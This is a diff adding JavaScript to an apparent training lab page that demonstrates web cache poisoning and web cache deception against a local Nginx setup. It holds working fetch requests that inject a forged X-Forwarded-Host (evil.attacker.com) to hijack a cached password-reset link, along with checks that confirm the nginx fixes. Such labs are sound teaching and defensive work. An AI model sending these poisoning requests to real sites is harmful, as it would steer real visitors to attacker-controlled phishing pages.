+  function highlightPoisonedHost(escaped, host) {
+    const safe = host.replace(/\./g, '\\.');
+    return escaped.replace(new RegExp(safe, 'g'), `<span class="leak">${host}</span>`);
+  }
+
+  // ── Poisoning Step 1: Attacker sends forged X-Forwarded-Host ─────────────
+  async function doPoison() {
+    document.getElementById('pbtn1').disabled = true;
+    const evilHost = 'evil.attacker.com';
+    set(pat(), spinHtml(`GET /support  X-Forwarded-Host: ${evilHost}  Pragma: no-cache …`));
+
+    try {
+      const resp = await fetch('/support', {
+        credentials: 'omit',
+        headers: {
+          'X-Forwarded-Host': evilHost,
+          'Pragma': 'no-cache',  // forces Nginx to bypass any existing cache entry
+        },
+      });
+      const body = await resp.text();
+      const cs = resp.headers.get('X-Cache-Status') || '—';
+
+      let h = '';
+      h += `<div class="banner b-danger">
+        ⚡ Cache poisoned! <strong>X-Forwarded-Host: ${esc(evilHost)}</strong> was reflected into the response body and stored by Nginx.<br>
+        <span style="font-weight:400;font-size:.8rem">Every visitor to /support will now receive this poisoned copy (10-min TTL).</span>
+      </div>`;
+      h += `<div class="req">GET /support HTTP/1.1</div>`;
+      h += `<div style="font-size:.72rem;color:var(--text-dim);margin:.15rem 0 .35rem">Request headers sent by attacker:</div>`;
+      h += `<div class="h-hit"><span class="hname">X-Forwarded-Host</span>: <span class="hval">${esc(evilHost)}</span></div>`;
+      h += `<div class="h-dim"><span class="hname">Pragma</span>: <span class="hval">no-cache</span></div>`;
+      h += `<hr class="div">`;
+      h += `<div style="margin-bottom:.2rem;color:var(--text-dim);font-size:.72rem">Response headers (X-Cache-Status: ${esc(cs)}):</div>`;
+      h += renderHeaders(resp.headers);
+      h += `<hr class="div">`;
+      h += `<div class="blabel">Response body — injected host <span style="color:var(--danger)">${esc(evilHost)}</span> highlighted:</div>`;
+      h += `<div class="btext">${highlightPoisonedHost(esc(body), evilHost)}</div>`;
+
+      set(pat(), h);
+      document.getElementById('pbtn2').disabled = false;
+      set(pvt(), `<div class="banner b-warning">Cache poisoned with host <code>${esc(evilHost)}</code>. Click Step 2 to see what a legitimate visitor gets.</div>`);
+      document.getElementById('ps1').classList.remove('active');
+      document.getElementById('ps1').classList.add('done');
+      document.getElementById('ps2').classList.add('active');
+    } catch(e) {
+      set(pat(), `<div style="color:var(--danger)">Error: ${esc(e.message)}</div>`);
+      document.getElementById('pbtn1').disabled = false;
+    }
+  }
+
+  // ── Poisoning Step 2: Victim visits /support normally ────────────────────
+  async function doVictimSupport() {
+    document.getElementById('pbtn2').disabled = true;
+    set(pvt(), spinHtml('GET /support  (no special headers) …'));
+    const evilHost = 'evil.attacker.com';
+
+    try {
+      const resp = await fetch('/support', { credentials: 'omit' });
+      const body = await resp.text();
+      const cs = resp.headers.get('X-Cache-Status') || '—';
+      const isHit = cs === 'HIT';
+      const isPoisoned = body.includes(evilHost);
+
+      let h = '';
+      if (isHit && isPoisoned) {
+        h += `<div class="banner b-danger">
+          ⚠ POISONED PAGE DELIVERED — X-Cache-Status: HIT<br>
+          <span style="font-weight:400;font-size:.8rem">Victim sent no special headers. Nginx served the poisoned cache entry. The password-reset link now points to <strong>${esc(evilHost)}</strong> — a phishing site the attacker controls.</span>
+        </div>`;
+      } else if (isHit) {
+        h += `<div class="banner b-warning">HIT but host not found in body — cache may have expired. Re-run Step 1.</div>`;
+      } else {
+        h += `<div class="banner b-info">X-Cache-Status: ${esc(cs)} — cache miss. Make sure Step 1 completed successfully.</div>`;
+      }
+
+      h += `<div class="req">GET /support HTTP/1.1</div>`;
+      h += `<div style="font-size:.72rem;color:var(--text-dim);margin:.15rem 0 .35rem">No special headers — completely normal browser request.</div>`;
+      h += `<hr class="div">`;
+      h += `<div style="margin-bottom:.2rem;color:var(--text-dim);font-size:.72rem">Response headers:</div>`;
+      h += renderHeaders(resp.headers);
+      h += `<hr class="div">`;
+      h += `<div class="blabel">Response body — password-reset link hijacked to <span style="color:var(--danger)">${esc(evilHost)}</span>:</div>`;
+      h += `<div class="btext">${highlightPoisonedHost(esc(body), evilHost)}</div>`;
+
+      set(pvt(), h);
+      if (isHit && isPoisoned) {
+        document.getElementById('ps2').classList.remove('active');
+        document.getElementById('ps2').classList.add('done');
+      } else {
+        document.getElementById('pbtn2').disabled = false;
+      }
+    } catch(e) {
+      set(pvt(), `<div style="color:var(--danger)">Error: ${esc(e.message)}</div>`);
+      document.getElementById('pbtn2').disabled = false;
+    }
+  }
+
+  // ── Mitigation Verification ─────────────────────────────────────────────────────
+  async function verifyWCDFix() {
+    document.getElementById('vbtn-wcd').disabled = true;
+    const el = document.getElementById('wcd-verify');
+    set(el, spinHtml('Priming cache then testing attacker request…'));
+    try {
+      // Prime: authenticated user hits crafted URL
+      await fetch(craftedUrl, { credentials: 'include' });
+      // Steal attempt: no cookies
+      const resp = await fetch(craftedUrl, { credentials: 'omit' });
+      const body = await resp.text();
+      const cs   = resp.headers.get('X-Cache-Status') || '—';
+      const leaked = body.includes('Welcome, ruchi') || body.includes('1234-5678');
+      let h = '';
+      if (!leaked) {
+        h += `<div class="banner b-success">✔ WCD FIX CONFIRMED — attack is blocked!<br>
+          <span style="font-weight:400">Attacker request returned no private data.<br>
+          X-Cache-Status: ${esc(cs)} &nbsp;·&nbsp; HTTP ${resp.status}</span></div>`;
+        h += `<div class="req">GET ${esc(craftedUrl)} (no cookie)</div>`;
+        h += `<div class="blabel">Response body (no account data present):</div>`;
+        h += `<div class="btext">${esc(body.substring(0, 500))}${body.length > 500 ? '…' : ''}</div>`;
+      } else {
+        h += `<div class="banner b-danger">✗ FIX NOT APPLIED — attack still works<br>
+          <span style="font-weight:400">Private data still returned. X-Cache-Status: ${esc(cs)}<br>
+          Edit nginx/nginx.conf, remove <code>proxy_ignore_headers</code>, add <code>proxy_no_cache $http_cookie</code>, rebuild.</span></div>`;
+      }
+      set(el, h);
+    } catch(e) {
+      set(el, `<div style="color:var(--danger)">Error: ${esc(e.message)}</div>`);
+    }
+    document.getElementById('vbtn-wcd').disabled = false;
+  }
+
+  async function verifyWCPFix() {
+    document.getElementById('vbtn-wcp').disabled = true;
+    const el = document.getElementById('wcp-verify');
+    set(el, spinHtml('Attempting to poison cache then checking victim response…'));
+    const evilHost = 'evil.attacker.com';
+    try {
+      // Poison attempt
+      await fetch('/support', {
+        credentials: 'omit',
+        headers: { 'X-Forwarded-Host': evilHost, 'Pragma': 'no-cache' },
+      });
+      // Victim visit (no special headers)
+      const resp = await fetch('/support', { credentials: 'omit' });
+      const body = await resp.text();
+      const cs   = resp.headers.get('X-Cache-Status') || '—';
+      const poisoned = body.includes(evilHost);
+      let h = '';
+      if (!poisoned) {
+        h += `<div class="banner b-success">✔ WCP FIX CONFIRMED — poisoning is blocked!<br>
+          <span style="font-weight:400">Victim response does not contain <code>evil.attacker.com</code>.<br>
+          X-Cache-Status: ${esc(cs)} &nbsp;·&nbsp; HTTP ${resp.status}</span></div>`;
+        h += `<div class="req">GET /support (no X-Forwarded-Host header)</div>`;
+        h += `<div class="blabel">Response body (clean — no injected host):</div>`;
+        h += `<div class="btext">${esc(body.substring(0, 500))}${body.length > 500 ? '…' : ''}</div>`;
+      } else {
+        h += `<div class="banner b-danger">✗ FIX NOT APPLIED — poisoning still works<br>
+          <span style="font-weight:400"><code>evil.attacker.com</code> found in victim response. X-Cache-Status: ${esc(cs)}<br>
+          Edit nginx/nginx.conf, strip <code>X-Forwarded-Host</code>, update <code>proxy_cache_key</code>, rebuild.</span></div>`;
+      }
+      set(el, h);
+    } catch(e) {
+      set(el, `<div style="color:var(--danger)">Error: ${esc(e.message)}</div>`);
+    }
+    document.getElementById('vbtn-wcp').disabled = false;
+  }
+</script>
+
+</body>
+</html>
